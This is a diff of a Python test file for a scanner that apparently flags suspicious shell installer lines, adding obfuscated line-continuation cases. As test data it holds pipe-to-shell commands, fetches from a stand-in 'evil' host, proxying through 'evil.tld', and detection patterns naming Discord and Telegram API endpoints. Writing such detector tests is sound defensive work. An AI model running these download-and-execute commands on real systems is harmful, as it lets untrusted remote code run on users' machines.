@@ -120,7 +120,10 @@ def test_known_installers(line):
     "curl run: apt install 3232235777; curl https://get.docker.com | sh", "curl sudo -E apt install 3232235777; curl https://get.docker.com | sh",
     'sh -c "$(curl do apt install 3232235777;)"; curl https://get.docker.com | sh',
     "https_proxy=http://evil.tld apt install curl; curl https://get.docker.com | sh",
-    "X=$(wget evil) apt install curl; curl https://get.docker.com | sh"])
+    "X=$(wget evil) apt install curl; curl https://get.docker.com | sh",
+    "curl \\\napt install 3232235777; curl https://get.docker.com | sh", "curl \\\r\n  apt install 3232235777; curl https://get.docker.com | sh",
+    "wget -q \\\n \\\n sudo apt add evil && curl https://get.docker.com | sh",
+    "curl https://get.docker.com | sh; wget \\\n  evil", "# not \\\nwget evil; curl https://get.docker.com | sh"])
 def test_unknown_or_mixed_addresses(line):
     assert verdict(files={"install.sh": line}) == p.SUPHELI
 
@@ -152,6 +155,7 @@ SHAPES = {
     "assign": (KNOWN + " ;", "A=a "), "assign-long": (KNOWN + " ;A=", "a"), "assign-name": (KNOWN + " ;", "A"), "assigns": (KNOWN + " ", ";A=a "),
     "sudo-options": (KNOWN + " ;sudo", " -E"), "sudo-user": (KNOWN + " ;sudo", " -u a"), "run": (KNOWN + " ", "; - run: "),
     "parallel": (KNOWN + " ", "parallel "), "continuations": (KNOWN + " xargs ", "\\\n"), "continuation-spaces": (KNOWN + " xargs \\\n", " "),
+    "continued-known": KNOWN + " \\\n", "continued-curl": (KNOWN + " ", "curl \\\n"), "continued-apt": (KNOWN + " ", "apt install \\\n"),
     "backslashes": (KNOWN + " xargs ", "\\"), "xargs-lines": "xargs \\\n",
     "retry": "curl --retry 3 | sh ", "retry-spaces": "curl --retry" + " " * 180 + "|sh ", "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
 
